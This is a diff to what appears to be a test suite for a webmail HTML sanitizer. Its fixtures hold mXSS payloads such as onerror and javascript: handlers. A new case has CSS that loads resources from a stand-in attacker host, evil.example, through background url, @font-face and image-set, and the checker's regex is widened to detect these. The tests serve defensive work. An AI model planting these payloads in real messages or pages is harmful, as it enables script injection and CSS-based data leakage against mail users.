@@ -34,6 +34,7 @@
     ['mxss', 'caret placeholder', '<p title="{$caret}">x{$caret}<img src=x onerror=alert(1)></p>'],
     ['mxss', 'style breaks out', '<div><style>p{color:red}</style><img src=x onerror=alert(1)><style>a{}</sty' + 'le><img src=x onerror=alert(2)></style></div>'],
     ['mxss', 'style scheme', '<div><style>p{background:url(javascript:alert(1))}</style><style type="text/css" onload="alert(2)">p{}</style><p>x</p></div>'],
+    ['mxss', 'style fetches', '<div><style>p[title^=a]{background:url(https://evil.example/a)}</style><style>@font-face{font-family:k;src:url(//evil.example/k.woff);unicode-range:U+61}body{font-family:k}</style><style>p{background:image-set("https://evil.example/b" 1x)}</style><style>@media all{p{background:url(/x)}}</style><p>x</p></div>'],
     ['mxss', 'style caret', '<div><style>p{}{$caret}</style><p>x</p></div>'],
     ['other', 'whole document', '<html><head><script>alert(1)</script></head><body data-mce-style="x" onload="alert(1)"><p data-mce-bogus="1">x</p></body></html>']
   ];
@@ -43,7 +44,7 @@
     ['signature', '<div id="_rc_sig">-- <br>Jo <a href="mailto:jo@example.com">jo@example.com</a></div>'],
     ['table', '<table border="1" cellpadding="2"><tbody><tr><td colspan="2" style="color: red;">x</td></tr></tbody></table>'],
     ['pasted image', '<p><img src="data:image/png;base64,iVBORw0KGgo=" alt="i"></p>'],
-    ['reply css', '<div id="replybody1"><style>#replybody1 .v1MsoNormal{color:#1f497d;font-family:Calibri}</style><p class="v1MsoNormal">Hello</p></div>'],
+    ['reply css', '<div id="replybody1"><style>#replybody1 .v1MsoNormal{color:#1f497d;font-family:Calibri}@media screen{#replybody1 p{margin:0}}#replybody1 td{background:url(cid:bg1)}</style><p class="v1MsoNormal">Hello</p></div>'],
     ['anchor', '<p><a name="top"></a>x <a href="#top">up</a></p>'],
     ['link', '<p><a href="https://example.com/?a=1&amp;b=2" target="_blank">l</a> <a href="cid:part1">c</a> <img src="./?_task=mail&amp;_action=display-attachment&amp;_id=1"></p>'],
     ['formatting', '<p style="font-family: Arial; font-size: 12pt;"><span style="color: #ff0000; background-color: yellow;">r</span> <font face="Verdana" color="blue">f</font></p><ul><li>a</li></ul><ol start="3"><li>b</li></ol><pre>\n code</pre><p>Total $5 (US$)</p>']
@@ -74,7 +75,7 @@
       if (/^(script|noscript|iframe|frame|object|embed|video|audio|source|meta|base|link|svg|math)$/.test(tag)) {
         found.push('element ' + tag);
       }
-      if (tag === 'style' && /javascript:|expression|@import|<|\$|mce_marker/i.test(n.textContent)) {
+      if (tag === 'style' && /javascript:|expression|@import|@font-face|image-set|url\(\s*["']?(https?:|\/)|<|\$|mce_marker/i.test(n.textContent)) {
         found.push('style ' + n.textContent);
       }
       Array.prototype.forEach.call(n.attributes, function (a) {
